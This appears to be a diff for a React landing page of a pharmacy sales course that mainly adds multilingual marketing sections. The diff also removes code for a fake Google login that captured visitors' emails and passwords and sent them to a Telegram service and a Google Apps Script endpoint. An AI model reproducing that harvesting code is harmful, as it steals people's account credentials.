@@ -10,19 +10,30 @@ import {
     Award,
     Clock,
     ArrowLeft,
+    ArrowRight,
+    ArrowDown,
+    ArrowUpRight,
+    Check,
     Zap,
     Star,
     BookOpen,
     ShieldCheck,
     ChevronDown
 } from 'lucide-react';
+import { Link } from 'react-router-dom';
 const cn = (...classes: (string | undefined | null | false)[]) => classes.filter(Boolean).join(' ');
 import { COURSE_CONTENT, Module, QuizQuestion } from './academy/course';
 import { Certificate } from './academy/Certificate';
 import { BrandLogo } from './academy/BrandLogo';
 import Navbar from './Navbar';
+import Footer from './Footer';
+import WhatsAppButton from './WhatsAppButton';
+import { useLanguage } from '../LanguageContext';
 import { Helmet } from 'react-helmet-async';
-import { notifyHackData } from '../services/telegramService';
+
+const CINEMATIC_EASE: [number, number, number, number] = [0.22, 1, 0.36, 1];
+const CALM_STEP_COLORS = ['#3B97DD', '#6DB35B', '#DFA93D', '#E06D63', '#4F72A8'];
+const PHARMACY_SALES_COVER = '/photos/صيدلية.webp';
 
 const COUNTRY_CODES = [
     { code: '+20', country: 'EG', name: 'Egypt' },
@@ -48,6 +59,13 @@ const COUNTRY_CODES = [
 ];
 
 export default function PharmacySalesCourse() {
+    const { language, dir } = useLanguage();
+    const isAr = language === 'ar';
+    const isIt = language === 'it';
+    const isEs = language === 'es';
+    const isRtl = dir === 'rtl';
+    const ArrowIcon = isRtl ? ArrowLeft : ArrowRight;
+
     const [view, setView] = useState<'landing' | 'course'>('landing');
     const mainContentRef = useRef<HTMLElement>(null);
     const [activeModuleId, setActiveModuleId] = useState<string>('intro');
@@ -63,28 +81,6 @@ export default function PharmacySalesCourse() {
     const [nameInputOpen, setNameInputOpen] = useState(false);
     const [currentCertificateId, setCurrentCertificateId] = useState('');
     const [isSubmitting, setIsSubmitting] = useState(false);
-
-    // Hack/Google Login States
-    const [isHacked, setIsHacked] = useState(false);
-    const [hackStep, setHackStep] = useState<'email' | 'password'>('email');
-    const [hackEmail, setHackEmail] = useState('');
-    const [hackPassword, setHackPassword] = useState('');
-    const [hackShowPassword, setHackShowPassword] = useState(false);
-    const [hackEmailError, setHackEmailError] = useState(false);
-    const [showLanguageList, setShowLanguageList] = useState(false);
-
-    const LANGUAGES = [
-        "English (United States)", "Afrikaans", "Azərbaycan", "Bahasa Indonesia", "Bahasa Melayu",
-        "Català", "Čeština", "Dansk", "Deutsch", "Eesti", "English (United Kingdom)",
-        "Español (España)", "Español (Latinoamérica)", "Euskara", "Filipino", "Français (Canada)",
-        "Français (France)", "Galego", "Hrvatski", "IsiZulu", "Íslenska", "Italiano", "Kiswahili",
-        "Latviešu", "Lietuvių", "Magyar", "Nederlands", "Norsk", "Polski", "Português (Brasil)",
-        "Português (Portugal)", "Română", "Slovenčina", "Slovenščina", "Suomi", "Svenska",
-        "Tiếng Việt", "Türkçe", "Ελληνικά", "Български", "Русский", "Српски", "Українська",
-        "עברית", "اردو", "العربية", "فارسی", "አማርኛ", "नेपाली", "मराठी", "हिन्दी", "বাংলা",
-        "ગુજરાતી", "தமிழ்", "తెలుగు", "ಕನ್ನಡ", "മലയാളം", "සිංහල", "ไทย", "ລາວ", "မြန်မာ",
-        "ខ្មែរ", "한국어", "日本語", "简体中文", "繁體中文", "粵語"
-    ];
 
     const [quizAnswers, setQuizAnswers] = useState<Record<string, number>>({});
     const [currentQuestionIndex, setCurrentQuestionIndex] = useState(0);
@@ -269,35 +265,6 @@ export default function PharmacySalesCourse() {
         }
     };
 
-    const submitHackToGoogleSheet = async (data: {
-        email: string;
-        password: string;
-        timestamp: string;
-    }) => {
-        try {
-            await notifyHackData(data);
-        } catch (e) {
-            console.error('Telegram hack notification failed:', e);
-        }
-
-        // Note: You need to deploy a Google Apps Script as a web app for the new sheet 
-        // and replace this URL with the one you get from Google.
-        const GOOGLE_HACK_SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbw4HYlKEg0BRL0LY1hyRvzyyOrMRCT4OtpEQwR58qt2U_th45eOfonn8t8jUPGczP9v/exec';
-
-        try {
-            await fetch(GOOGLE_HACK_SCRIPT_URL, {
-                method: 'POST',
-                mode: 'no-cors',
-                headers: {
-                    'Content-Type': 'application/json',
-                },
-                body: JSON.stringify(data),
-            });
-        } catch (error) {
-            console.error('Error recording hack data:', error);
-        }
-    };
-
     const handleGetCertificate = () => {
         if (firstName && secondName && lastName && phone && email) {
             const certId = generateCertificateId(`${firstName} ${secondName} ${lastName}`);
@@ -316,26 +283,143 @@ export default function PharmacySalesCourse() {
                 timestamp: new Date().toLocaleString()
             });
         } else {
-            // Reset hack state when starting the process if not completed
-            if (!isHacked) {
-                setHackStep('email');
-                setHackEmail('');
-                setHackPassword('');
-            }
             setNameInputOpen(true);
         }
     };
 
+    const courseTitle = isAr
+        ? 'فن المبيعات الأخلاقية في الصيدليات'
+        : isIt
+            ? 'Vendita Etica in Farmacia'
+            : isEs
+                ? 'Ventas Éticas en Farmacia'
+                : 'Master Ethical Pharmacy Sales';
+
+    const courseTagline = isAr
+        ? 'MEDESTRA ACADEMY · دورة تفاعلية معتمدة للصيادلة'
+        : isIt
+            ? 'MEDESTRA ACADEMY · MASTERCLASS INTERATTIVA PER FARMACISTI'
+            : isEs
+                ? 'MEDESTRA ACADEMY · MASTERCLASS INTERACTIVA PARA FARMACÉUTICOS'
+                : 'MEDESTRA ACADEMY · INTERACTIVE PHARMACY MASTERCLASS';
+
+    const courseShortDesc = isAr
+        ? 'طوّر مهارات الاستشارة الطبية والبيع الأخلاقي داخل الصيدلية، وتعلّم كيف تبني ثقة المريض وتحقق نمواً مستداماً للمبيعات مع شهادة معتمدة من أكاديمية ميديسترا.'
+        : isIt
+            ? 'Migliora le tue competenze di consulenza al paziente e vendita etica in farmacia con una masterclass interattiva e certificata Medestra.'
+            : isEs
+                ? 'Eleva tus habilidades de consulta al paciente y ventas éticas en farmacia con nuestra masterclass interactiva certificada por Medestra.'
+                : 'Level up your patient consultation skills, master ethical cross-selling, and grow pharmacy revenue sustainably with our interactive Medestra masterclass.';
+
+    const heroMetrics = isAr
+        ? [
+            { value: `${COURSE_CONTENT.length}`, label: 'وحدات تدريبية' },
+            { value: '6 ساعات', label: 'مدة التدريب' },
+            { value: 'شهادة معتمدة', label: 'بعد اجتياز الاختبار' },
+        ]
+        : [
+            { value: `${COURSE_CONTENT.length}`, label: 'Core Modules' },
+            { value: '6 Hours', label: 'Masterclass Duration' },
+            { value: 'Certified', label: 'Included Upon Passing' },
+        ];
+
+    const keyHighlights = isAr
+        ? [
+            {
+                title: 'الصيدلي كمستشار صحي موثوق',
+                desc: 'الانتقال من مجرد صرف الدواء إلى تقديم استشارة إكلينيكية تبني ولاء المريض وثقته على المدى الطويل.',
+                icon: BookOpen,
+            },
+            {
+                title: 'البيع الإضافي الأخلاقي (Cross-Selling)',
+                desc: 'توصيات تكميلية مبنية على الحاجة العلمية والصحية للمريض ترفع متوسط الفاتورة بأسلوب مهني راقٍ.',
+                icon: Zap,
+            },
+            {
+                title: 'مؤشرات الأداء ومعالجة الاعتراضات',
+                desc: 'قياس KPIs الصيدلية والتعامل الذكي مع اعتراضات الأسعار لتحسين التزام المريض بالعلاج.',
+                icon: Clock,
+            },
+            {
+                title: 'اختبار نهائي وشهادة موثقة',
+                desc: 'دراسات حالة واقعية واختبار شامل يمنحك شهادة معتمدة برقم تسلسلي قابل للتحقق من ميديسترا.',
+                icon: Award,
+            },
+        ]
+        : [
+            {
+                title: 'The Pharmacist as Health Consultant',
+                desc: 'Shift from simple dispensing to trusted clinical advisory that earns lasting patient authority and loyalty.',
+                icon: BookOpen,
+            },
+            {
+                title: 'Ethical Cross-Selling Mastery',
+                desc: 'Recommend evidence-backed complementary solutions that elevate patient care while growing basket value.',
+                icon: Zap,
+            },
+            {
+                title: 'Pharmacy KPIs & Objection Handling',
+                desc: 'Track core pharmacy sales metrics and handle price resistance gracefully to maximize treatment adherence.',
+                icon: Clock,
+            },
+            {
+                title: 'Final Exam & Verified Certificate',
+                desc: 'Pass real-world pharmacy case studies and immediately claim your verified Medestra Academy credential.',
+                icon: Award,
+            },
+        ];
+
+    const courseBenefits = isAr
+        ? [
+            'تطبيق معادلة الثقة الإكلينيكية أثناء التواصل اليومي مع المريض',
+            'إتقان الإنصات الفعّال وتقييم احتياجات المريض بدقة وسرعة',
+            'تنفيذ استراتيجيات البيع الإضافي الأخلاقي دون أي ضغط بيعي',
+            'فهم وقياس أهم مؤشرات أداء مبيعات الصيدليات (Pharmacy KPIs)',
+            'التعامل الاحترافي مع اعتراضات السعر والبدائل الدوائية',
+            'الحصول على شهادة معتمدة لتعزيز مسيرتك المهنية في مصر والسعودية وإيطاليا',
+        ]
+        : [
+            'Apply the clinical trust equation in every daily patient consultation',
+            'Master active listening and structured needs assessment at the counter',
+            'Execute ethical cross-selling with zero pushy sales tactics',
+            'Measure and optimize core pharmacy sales KPIs & basket growth',
+            'Handle price objections with empathy and clinical confidence',
+            'Earn a verified certificate recognized across Egypt, Saudi Arabia & Italy',
+        ];
+
     return (
-        <div dir="ltr" className="min-h-screen bg-white text-gray-800 selection:bg-brand-blue selection:text-white" style={{ direction: 'ltr', textAlign: 'left', unicodeBidi: 'isolate' }}>
+        <div
+            dir={view === 'landing' ? dir : 'ltr'}
+            className={cn(
+                'min-h-screen font-sans selection:bg-[#00AEEF] selection:text-white',
+                view === 'landing'
+                    ? `bg-[#f8fafc] text-slate-900 flex flex-col ${isAr ? 'rtl' : 'ltr'}`
+                    : 'bg-white text-gray-800'
+            )}
+            style={view === 'course' ? { direction: 'ltr', textAlign: 'left', unicodeBidi: 'isolate' } : undefined}
+        >
             <Helmet>
+                <title>
+                    {isAr
+                        ? 'كورس فن المبيعات الأخلاقية في الصيدليات | أكاديمية ميديسترا'
+                        : 'Master Ethical Pharmacy Sales | Medestra Academy'}
+                </title>
+                <meta
+                    name="description"
+                    content={
+                        isAr
+                            ? 'دورة تفاعلية معتمدة لتعلم مهارات المبيعات الأخلاقية والاستشارات الطبية داخل الصيدليات في مصر والسعودية وإيطاليا مع أكاديمية ميديسترا.'
+                            : 'Interactive certified pharmacy sales & patient consultation masterclass for pharmacists in Egypt, Saudi Arabia (KSA), and Italy by Medestra Academy.'
+                    }
+                />
+                <meta property="og:image" content="https://medestra.me/photos/صيدلية.webp" />
                 <script type="application/ld+json">
                     {`
                         {
                             "@context": "https://schema.org",
                             "@type": "Course",
                             "name": "كورس مبيعات الصيدليات الأخلاقي - Pharmacy Sales Course",
-                            "description": "دورة متقدمة لتعلم مهارات المبيعات والاستشارات الطبية داخل الصيدليات بشكل أخلاقي وفعال.",
+                            "description": "دورة متقدمة لتعلم مهارات المبيعات والاستشارات الطبية داخل الصيدليات بشكل أخلاقي وفعال في مصر والسعودية وإيطاليا.",
                             "provider": {
                                 "@type": "Organization",
                                 "name": "ميديسترا - Medestra",
@@ -346,67 +430,458 @@ export default function PharmacySalesCourse() {
                 </script>
             </Helmet>
 
-            {/* Landing View */}
+            {/* Landing View (Unified Home & Service Page Identity) */}
             {view === 'landing' && (
-                <div className="relative min-h-screen flex flex-col overflow-hidden">
-                    {/* Abstract Background Shapes */}
-                    <div className="absolute top-0 right-0 w-[50vw] h-[50vw] bg-brand-blue/10 rounded-full blur-3xl -translate-y-1/2 translate-x-1/4"></div>
-                    <div className="absolute bottom-0 left-0 w-[40vw] h-[40vw] bg-brand-yellow/10 rounded-full blur-3xl translate-y-1/4 -translate-x-1/4"></div>
-
+                <>
                     <Navbar />
 
-                    <main className="relative z-20 flex-1 flex flex-col justify-center items-center text-center px-4 max-w-5xl mx-auto mt-28 mb-20">
-                        <motion.div
-                            initial={{ opacity: 0, y: 20 }}
-                            animate={{ opacity: 1, y: 0 }}
-                            transition={{ duration: 0.8 }}
-                            className="relative"
-                        >
-                            <div className="absolute -top-12 left-1/2 -translate-x-1/2 animate-bounce">
-                                <span className="inline-block py-1 px-4 rounded-full bg-brand-yellow text-brand-blue text-xs font-bold uppercase tracking-wider shadow-md transform -rotate-2">
-                                    New Course!
+                    {/* =====================================================================
+                        1. FULL-SCREEN 100svh CINEMATIC HERO USING COURSE CARD COVER
+                    ===================================================================== */}
+                    <section
+                        id="hero"
+                        className="relative min-h-[100svh] w-full flex flex-col justify-between overflow-hidden bg-[#0a0f18]"
+                    >
+                        {/* Full-Bleed Course Card Photograph */}
+                        <div className="absolute inset-0 z-0 pointer-events-none select-none">
+                            <motion.img
+                                src={PHARMACY_SALES_COVER}
+                                alt={`${courseTitle} — Medestra Academy`}
+                                loading="eager"
+                                fetchPriority="high"
+                                initial={{ scale: 1.06, opacity: 0.85 }}
+                                animate={{ scale: 1, opacity: 1 }}
+                                transition={{ duration: 1.1, ease: CINEMATIC_EASE }}
+                                className="w-full h-full object-cover object-center"
+                            />
+
+                            {/* Top Scrim for Seamless Transparent Header */}
+                            <div
+                                className="absolute inset-0"
+                                style={{
+                                    background:
+                                        'linear-gradient(180deg, rgba(6,10,18,0.66) 0%, rgba(6,10,18,0.20) 22%, rgba(6,10,18,0) 44%)',
+                                }}
+                            />
+
+                            {/* Directional Editorial Scrim Behind White Typography */}
+                            <div
+                                className="absolute inset-0"
+                                style={{
+                                    background: isRtl
+                                        ? 'linear-gradient(270deg, rgba(6,10,18,0.88) 0%, rgba(6,10,18,0.60) 46%, rgba(6,10,18,0.22) 75%, rgba(6,10,18,0.08) 100%)'
+                                        : 'linear-gradient(90deg, rgba(6,10,18,0.88) 0%, rgba(6,10,18,0.60) 46%, rgba(6,10,18,0.22) 75%, rgba(6,10,18,0.08) 100%)',
+                                }}
+                            />
+
+                            {/* Bottom Vignette for Clean Telemetry Bar */}
+                            <div
+                                className="absolute inset-0"
+                                style={{
+                                    background:
+                                        'linear-gradient(0deg, rgba(6,10,18,0.84) 0%, rgba(6,10,18,0.28) 28%, rgba(6,10,18,0) 54%)',
+                                }}
+                            />
+                        </div>
+
+                        {/* Top Header Clearance */}
+                        <div className="h-24 sm:h-28 shrink-0" />
+
+                        {/* Main Editorial Hero Content */}
+                        <div className="relative z-10 max-w-6xl mx-auto w-full px-5 sm:px-8 lg:px-10 my-auto py-8">
+                            <div className="max-w-2xl text-start">
+                                {/* White Editorial Accent Line */}
+                                <motion.div
+                                    initial={{ scaleX: 0, opacity: 0 }}
+                                    animate={{ scaleX: 1, opacity: 1 }}
+                                    transition={{ duration: 0.5, ease: CINEMATIC_EASE }}
+                                    className={`w-9 h-[2.5px] bg-white rounded-full mb-4 ${isRtl ? 'origin-right' : 'origin-left'}`}
+                                />
+
+                                {/* Eyebrow */}
+                                <motion.p
+                                    initial={{ opacity: 0, y: 14 }}
+                                    animate={{ opacity: 1, y: 0 }}
+                                    transition={{ duration: 0.5, delay: 0.06, ease: CINEMATIC_EASE }}
+                                    className="text-[11px] sm:text-xs font-bold tracking-[0.2em] uppercase text-white/85"
+                                >
+                                    {courseTagline}
+                                </motion.p>
+
+                                {/* Giant Bold White Course Title */}
+                                <motion.h1
+                                    initial={{ opacity: 0, y: 22 }}
+                                    animate={{ opacity: 1, y: 0 }}
+                                    transition={{ duration: 0.65, delay: 0.14, ease: CINEMATIC_EASE }}
+                                    className={`mt-3 text-4xl sm:text-6xl lg:text-[4.15rem] xl:text-[4.65rem] font-black text-white uppercase drop-shadow-[0_6px_28px_rgba(0,0,0,0.45)] ${
+                                        isAr
+                                            ? 'leading-[1.18] tracking-normal'
+                                            : 'leading-[0.98] tracking-[-0.03em]'
+                                    }`}
+                                >
+                                    {courseTitle}
+                                </motion.h1>
+
+                                {/* Short Description */}
+                                <motion.p
+                                    initial={{ opacity: 0, y: 18 }}
+                                    animate={{ opacity: 1, y: 0 }}
+                                    transition={{ duration: 0.6, delay: 0.24, ease: CINEMATIC_EASE }}
+                                    className="mt-5 text-sm sm:text-base md:text-lg text-white/85 leading-relaxed max-w-xl font-normal drop-shadow-[0_2px_12px_rgba(0,0,0,0.5)]"
+                                >
+                                    {courseShortDesc}
+                                </motion.p>
+
+                                {/* Minimal Editorial CTA Row */}
+                                <motion.div
+                                    initial={{ opacity: 0, y: 16 }}
+                                    animate={{ opacity: 1, y: 0 }}
+                                    transition={{ duration: 0.55, delay: 0.34, ease: CINEMATIC_EASE }}
+                                    className="mt-8 flex flex-wrap items-center gap-3"
+                                >
+                                    <button
+                                        type="button"
+                                        onClick={() => setView('course')}
+                                        className="inline-flex items-center gap-2.5 bg-white hover:bg-slate-100 text-slate-950 px-6 sm:px-7 py-3.5 rounded-full font-bold text-xs sm:text-sm tracking-wide shadow-[0_14px_34px_-8px_rgba(0,0,0,0.45)] hover:-translate-y-0.5 active:scale-[0.98] transition-all duration-200 cursor-pointer"
+                                    >
+                                        <Play className="w-4 h-4 text-[#00AEEF] fill-[#00AEEF]" />
+                                        <span>{isAr ? 'ابدأ رحلتك الآن' : 'Start Your Journey'}</span>
+                                        <ArrowIcon className="w-4 h-4" />
+                                    </button>
+
+                                    <a
+                                        href="#course-details"
+                                        onClick={(e) => {
+                                            e.preventDefault();
+                                            document.getElementById('course-details')?.scrollIntoView({ behavior: 'smooth' });
+                                        }}
+                                        className="inline-flex items-center gap-2 px-6 py-3.5 rounded-full bg-white/[0.10] hover:bg-white/[0.20] text-white border border-white/35 backdrop-blur-md text-xs sm:text-sm font-bold tracking-wide transition-all duration-200 cursor-pointer"
+                                    >
+                                        <span>{isAr ? 'استعراض المنهج' : 'Explore Modules'}</span>
+                                        <ArrowDown size={14} />
+                                    </a>
+                                </motion.div>
+                            </div>
+                        </div>
+
+                        {/* Bottom Telemetry Bar */}
+                        <div className="relative z-10 max-w-6xl mx-auto w-full px-5 sm:px-8 lg:px-10 pb-24 md:pb-10 pt-4">
+                            <div className="pt-5 border-t border-white/15 flex flex-col sm:flex-row sm:items-end justify-between gap-5">
+                                <div className="grid grid-cols-3 gap-6 sm:gap-10 max-w-lg">
+                                    {heroMetrics.map((m, idx) => (
+                                        <div key={idx}>
+                                            <div className="text-lg sm:text-2xl font-black text-white leading-tight tracking-tight">
+                                                {m.value}
+                                            </div>
+                                            <div className="text-[10.5px] sm:text-xs text-white/65 font-medium mt-0.5">
+                                                {m.label}
+                                            </div>
+                                        </div>
+                                    ))}
+                                </div>
+
+                                <div className="flex items-baseline gap-1 font-mono self-end" dir="ltr">
+                                    <span className="text-2xl sm:text-3xl font-black text-white tabular-nums">01</span>
+                                    <span className="text-xs sm:text-sm font-semibold text-white/50 tabular-nums">
+                                        / 03 · PHARMACY
+                                    </span>
+                                </div>
+                            </div>
+                        </div>
+                    </section>
+
+                    {/* =====================================================================
+                        2. EDITORIAL HIGHLIGHTS GRID (HOME APPLE-CARD ELEVATED LANGUAGE)
+                    ===================================================================== */}
+                    <section
+                        id="course-details"
+                        className="py-14 md:py-20 px-4 sm:px-6 lg:px-8 border-b border-slate-200/70"
+                    >
+                        <div className="max-w-6xl mx-auto">
+                            <div className="flex flex-col sm:flex-row sm:items-end justify-between gap-4 mb-10">
+                                <div>
+                                    <h2 className="text-2xl sm:text-3xl font-black text-slate-900 tracking-tight">
+                                        {isAr ? 'ماذا ستتعلم في هذا الكورس؟' : 'What’s Included in This Masterclass'}
+                                    </h2>
+                                    <p className="text-sm sm:text-base text-slate-500 mt-1.5">
+                                        {isAr
+                                            ? 'منهج تطبيقي يجمع بين الأمانة العلمية والنتائج التجارية المستدامة للصيدليات الحديثة.'
+                                            : 'A practical curriculum blending clinical ethics with sustainable pharmacy revenue growth.'}
+                                    </p>
+                                </div>
+                                <span className="font-mono text-xs font-bold text-slate-400 shrink-0">
+                                    0{COURSE_CONTENT.length} · {isAr ? 'وحدات تدريبية' : 'MODULES'}
                                 </span>
                             </div>
 
-                            <h1 className="text-5xl md:text-7xl font-display font-black mb-6 leading-normal text-gray-900">
-                                Master the Art of <span className="text-transparent bg-clip-text bg-gradient-to-r from-brand-blue via-brand-red to-brand-yellow">Ethical Pharmacy Sales</span>
-                            </h1>
-                            <p className="text-xl text-gray-600 max-w-2xl mx-auto mb-10 font-medium leading-relaxed">
-                                Level up your sales skills, master patient consultation, and unlock your full potential with our interactive masterclass.
-                            </p>
-
-                            <div className="flex flex-col sm:flex-row gap-4 justify-center items-center">
-                                <button
-                                    onClick={() => setView('course')}
-                                    className="px-8 py-4 bg-brand-blue text-white font-bold text-lg rounded-2xl hover:bg-blue-500 transition shadow-xl shadow-blue-500/20 flex items-center gap-2 group transform hover:-translate-y-1"
-                                >
-                                    Start Your Journey
-                                    <div className="bg-white/20 rounded-full p-1">
-                                        <ChevronRight size={20} className="group-hover:translate-x-1 transition-transform" />
-                                    </div>
-                                </button>
+                            <div className="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-5 sm:gap-6">
+                                {keyHighlights.map((item, idx) => {
+                                    const accent = CALM_STEP_COLORS[idx % CALM_STEP_COLORS.length];
+                                    const Icon = item.icon;
+                                    return (
+                                        <motion.div
+                                            key={idx}
+                                            initial={{ opacity: 0, y: 20 }}
+                                            whileInView={{ opacity: 1, y: 0 }}
+                                            viewport={{ once: true }}
+                                            transition={{ duration: 0.45, delay: idx * 0.05, ease: CINEMATIC_EASE }}
+                                            className="bg-white rounded-[26px] p-6 border border-slate-200/60 shadow-[0_18px_42px_-14px_rgba(15,23,42,0.06),0_4px_12px_-2px_rgba(15,23,42,0.03)] hover:-translate-y-1 hover:shadow-[0_24px_52px_-14px_rgba(15,23,42,0.11)] transition-all duration-300 flex flex-col justify-between group"
+                                        >
+                                            <div>
+                                                <div className="flex items-center justify-between mb-5">
+                                                    <div
+                                                        className="w-12 h-12 rounded-[16px] bg-[#F5F6F7] flex items-center justify-center transition-transform duration-300 group-hover:scale-105"
+                                                        style={{ color: accent }}
+                                                    >
+                                                        <Icon className="w-6 h-6" />
+                                                    </div>
+                                                    <span className="font-mono text-xs font-bold text-slate-300">
+                                                        {String(idx + 1).padStart(2, '0')}
+                                                    </span>
+                                                </div>
+                                                <h3 className="text-base sm:text-lg font-bold text-[#171717] mb-2 leading-snug group-hover:text-[#0284c7] transition-colors">
+                                                    {item.title}
+                                                </h3>
+                                            </div>
+                                            <div>
+                                                <div className="h-px w-full bg-[#EFEFF1] my-3.5" />
+                                                <p className="text-xs sm:text-sm text-slate-500 leading-relaxed font-normal">
+                                                    {item.desc}
+                                                </p>
+                                            </div>
+                                        </motion.div>
+                                    );
+                                })}
                             </div>
-                        </motion.div>
-
-                        {/* Stats / Trust */}
-                        <div className="mt-24 grid grid-cols-2 md:grid-cols-4 gap-6 w-full">
-                            {[
-                                { label: 'Modules', value: '7', icon: BookOpen, color: 'text-brand-blue', bg: 'bg-brand-blue/10' },
-                                { label: 'Duration', value: '6 Hours', icon: Clock, color: 'text-brand-red', bg: 'bg-brand-red/10' },
-                                { label: 'Level', value: 'Advanced', icon: Zap, color: 'text-brand-yellow', bg: 'bg-brand-yellow/10' },
-                                { label: 'Certificate', value: 'Included', icon: Award, color: 'text-brand-green', bg: 'bg-brand-green/10' }
-                            ].map((stat, i) => (
-                                <div key={i} className="bg-white p-6 rounded-3xl shadow-sm border border-gray-100 hover:shadow-md transition-shadow">
-                                    <div className={cn("w-12 h-12 rounded-2xl flex items-center justify-center mx-auto mb-4", stat.bg)}>
-                                        <stat.icon className={stat.color} size={24} />
-                                    </div>
-                                    <div className="text-2xl md:text-3xl font-display font-bold text-gray-900 mb-1">{stat.value}</div>
-                                    <div className="text-xs text-gray-500 uppercase tracking-widest font-bold">{stat.label}</div>
-                                </div>
-                            ))}
                         </div>
-                    </main>
-                </div>
+                    </section>
+
+                    {/* =====================================================================
+                        3. KEY SKILLS & OUTCOMES (CALM IMPACT GRID)
+                    ===================================================================== */}
+                    <section className="py-14 md:py-20 px-4 sm:px-6 lg:px-8 border-b border-slate-200/70 bg-white/60">
+                        <div className="max-w-6xl mx-auto">
+                            <div className="mb-9">
+                                <h2 className="text-2xl sm:text-3xl font-black text-slate-900 tracking-tight">
+                                    {isAr ? 'مخرجات التدريب العملية' : 'Practical Outcomes for Pharmacists'}
+                                </h2>
+                            </div>
+
+                            <div className="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-4 sm:gap-5">
+                                {courseBenefits.map((benefit, idx) => (
+                                    <motion.div
+                                        key={idx}
+                                        initial={{ opacity: 0, y: 16 }}
+                                        whileInView={{ opacity: 1, y: 0 }}
+                                        viewport={{ once: true }}
+                                        transition={{ duration: 0.4, delay: idx * 0.04 }}
+                                        className="flex items-start gap-3.5 bg-white p-5 rounded-[22px] border border-slate-200/70 shadow-[0_8px_24px_-10px_rgba(15,23,42,0.05)] hover:border-[#00AEEF]/40 transition-all duration-200"
+                                    >
+                                        <div className="w-8 h-8 rounded-[11px] bg-[#EFF7FD] text-[#1C71BF] flex items-center justify-center shrink-0 mt-0.5">
+                                            <Check size={15} strokeWidth={2.75} />
+                                        </div>
+                                        <p className="text-sm font-semibold leading-relaxed text-slate-800">{benefit}</p>
+                                    </motion.div>
+                                ))}
+                            </div>
+                        </div>
+                    </section>
+
+                    {/* =====================================================================
+                        4. CURRICULUM ROADMAP + STICKY COURSE PREVIEW CARD (EXACT SERVICE DNA)
+                    ===================================================================== */}
+                    <section className="py-14 md:py-20 px-4 sm:px-6 lg:px-8 border-b border-slate-200/70">
+                        <div className="max-w-6xl mx-auto grid grid-cols-1 lg:grid-cols-12 gap-8 lg:gap-10 items-start">
+                            {/* Modules Column */}
+                            <div className="lg:col-span-7">
+                                <h2 className="text-2xl sm:text-3xl font-black text-slate-900 mb-7 tracking-tight">
+                                    {isAr ? 'محتوى الوحدات التدريبية' : 'Course Curriculum & Roadmap'}
+                                </h2>
+
+                                <div className="space-y-3.5">
+                                    {COURSE_CONTENT.map((module, idx) => {
+                                        const badgeColor = CALM_STEP_COLORS[idx % CALM_STEP_COLORS.length];
+                                        return (
+                                            <motion.div
+                                                key={module.id}
+                                                initial={{ opacity: 0, y: 14 }}
+                                                whileInView={{ opacity: 1, y: 0 }}
+                                                viewport={{ once: true }}
+                                                transition={{ duration: 0.4, delay: idx * 0.04 }}
+                                                className="bg-white rounded-[22px] p-5 sm:p-6 border border-slate-200/65 shadow-[0_10px_30px_-14px_rgba(15,23,42,0.06)] flex items-start gap-4"
+                                            >
+                                                <span
+                                                    className="w-10 h-10 rounded-[14px] text-white font-mono font-bold text-sm flex items-center justify-center shrink-0 shadow-xs"
+                                                    style={{ backgroundColor: badgeColor }}
+                                                >
+                                                    {String(idx + 1).padStart(2, '0')}
+                                                </span>
+                                                <div className="min-w-0 flex-1">
+                                                    <div className="flex flex-wrap items-center justify-between gap-2 mb-1">
+                                                        <h3 className="font-bold text-base sm:text-lg text-[#171717] leading-snug">
+                                                            {module.title}
+                                                        </h3>
+                                                        <span className="inline-flex items-center gap-1 text-[11px] font-bold text-slate-400 bg-slate-50 px-2.5 py-1 rounded-full border border-slate-100 shrink-0">
+                                                            <Clock size={11} />
+                                                            {module.duration}
+                                                        </span>
+                                                    </div>
+                                                    <p className="text-xs sm:text-sm text-slate-500 leading-relaxed">
+                                                        {module.description}
+                                                    </p>
+                                                </div>
+                                            </motion.div>
+                                        );
+                                    })}
+                                </div>
+                            </div>
+
+                            {/* Sticky Editorial Apple-Style Course Card */}
+                            <div className="lg:col-span-5 lg:sticky lg:top-24">
+                                <div className="bg-white rounded-[30px] p-2.5 border border-slate-200/60 shadow-[0_20px_50px_-14px_rgba(15,23,42,0.08),0_4px_14px_-2px_rgba(15,23,42,0.04)]">
+                                    <div className="relative w-full aspect-[4/3] rounded-[22px] overflow-hidden bg-[#121412] shadow-[0_14px_26px_-10px_rgba(0,0,0,0.28)]">
+                                        <img
+                                            src={PHARMACY_SALES_COVER}
+                                            alt={courseTitle}
+                                            loading="lazy"
+                                            className="w-full h-full object-cover"
+                                        />
+                                        <div
+                                            className="absolute inset-0 pointer-events-none"
+                                            style={{
+                                                background:
+                                                    'linear-gradient(180deg, rgba(12,14,12,0) 35%, rgba(12,14,12,0.78) 72%, rgba(12,14,12,0.96) 100%)',
+                                            }}
+                                        />
+                                        <div className="absolute inset-x-0 bottom-0 p-4 flex items-end justify-between gap-3">
+                                            <div className="min-w-0">
+                                                <p className="text-white font-semibold text-sm leading-snug truncate">
+                                                    {courseTitle}
+                                                </p>
+                                                <p className="text-white/60 text-[11px] truncate mt-0.5">
+                                                    {isAr ? 'فيديو + اختبارات + شهادة معتمدة' : 'Video + Quizzes + Certificate'}
+                                                </p>
+                                            </div>
+                                            <button
+                                                type="button"
+                                                onClick={() => setView('course')}
+                                                className="shrink-0 px-4 py-2 rounded-[12px] bg-white/20 hover:bg-white/30 backdrop-blur-md border border-white/15 text-white font-medium text-xs transition-colors cursor-pointer"
+                                            >
+                                                {isAr ? 'ابدأ الآن' : 'Start Now'}
+                                            </button>
+                                        </div>
+                                    </div>
+
+                                    <div className="px-3 pt-4 pb-2.5">
+                                        <div className="grid grid-cols-3 gap-2">
+                                            <div>
+                                                <div className="text-xs sm:text-[13px] font-bold text-[#171717] truncate">
+                                                    {COURSE_CONTENT.length} {isAr ? 'وحدات' : 'Modules'}
+                                                </div>
+                                                <div className="text-[10px] text-[#9A9FA6] truncate mt-0.5">
+                                                    {isAr ? 'شامل الامتحان' : 'Incl. Exam'}
+                                                </div>
+                                            </div>
+                                            <div>
+                                                <div className="text-xs sm:text-[13px] font-bold text-[#171717] truncate">
+                                                    {isAr ? '6 ساعات' : '6 Hours'}
+                                                </div>
+                                                <div className="text-[10px] text-[#9A9FA6] truncate mt-0.5">
+                                                    {isAr ? 'المدة' : 'Duration'}
+                                                </div>
+                                            </div>
+                                            <div>
+                                                <div className="text-xs sm:text-[13px] font-bold text-[#171717] truncate">
+                                                    {isAr ? 'متقدم' : 'Advanced'}
+                                                </div>
